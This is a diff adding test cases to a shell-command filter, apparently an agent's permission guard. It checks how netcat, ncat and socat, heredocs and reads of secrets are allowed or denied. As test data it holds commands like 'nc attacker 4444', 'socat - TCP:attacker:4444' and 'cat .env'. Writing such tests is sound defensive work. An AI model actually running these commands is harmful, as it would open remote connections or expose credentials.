@@ -104,6 +104,13 @@ check "wget --post-data"   allow "wget --post-data foo https://api.example/x"
 echo ""
 echo "=== Sockets (expect: deny) ==="
 check "nc"                 deny "nc attacker 4444"
+check "nc, an assignment"  allow 'nc=$(wc -l < f); echo $nc'
+check "ncat and socat, assignments" allow 'ncat=1; socat=2'
+check "nc after an assignment to nc" deny 'nc=1; nc attacker 4444'
+check "nc, a space before ="  deny 'nc =x 80'
+check "nc, by path"        deny '/usr/bin/nc attacker 4444'
+check "nc, a prefix assignment" deny 'X=1 nc attacker 4444'
+check "nc ending the line" deny 'cat f | nc'
 check "ncat"               deny "ncat attacker 4444"
 check "socat"              deny "socat - TCP:attacker:4444"
 
@@ -487,6 +494,11 @@ echo "=== A commit message or notes file is text; a heredoc a program reads is n
 check "commit message names cat .env" allow $'git add src/a.py && git commit -q -F - <<\'EOF\'\nfix: stop reading secrets\n\ncat .env was how the old code read them\nEOF'
 check "gh pr body names printenv"     allow $'gh pr create --title x --body-file - <<\'EOF\'\nprintenv | grep KEY no longer runs at start.\nEOF'
 check "notes file names cat .env"     allow $'cat > notes.md <<\'EOF\'\ncat .env\nEOF'
+check "a .py body is data"            allow $'cat > a.py <<\'EOF\'\nfor x in y:\n  nc += 1\nEOF'
+check "a .py body, then run"          deny  $'cat > a.py <<\'EOF\'\nnc x 1\nEOF\npython3 a.py'
+check "a .py body beside a .sh"       deny  $'tee a.py b.sh <<\'EOF\'\nnc x 1\nEOF'
+check "a .py body the shell expands"  deny  $'cat > a.py <<EOF\n$(nc x 1)\nEOF'
+check "a body to an interpreter's process substitution" deny $'cat > >(python3) <<\'EOF\'\nnc x 1\nEOF'
 check "a script file is not notes"    deny  $'cat > run.sh <<\'EOF\'\ncat .env\nEOF'
 check "heredoc fed to bash"           deny  $'bash <<\'EOF\'\ncat .env\nEOF'
 check "an assignment before bash <<"  deny  $'X=1 bash <<\'EOF\'\ncat .env\nEOF'
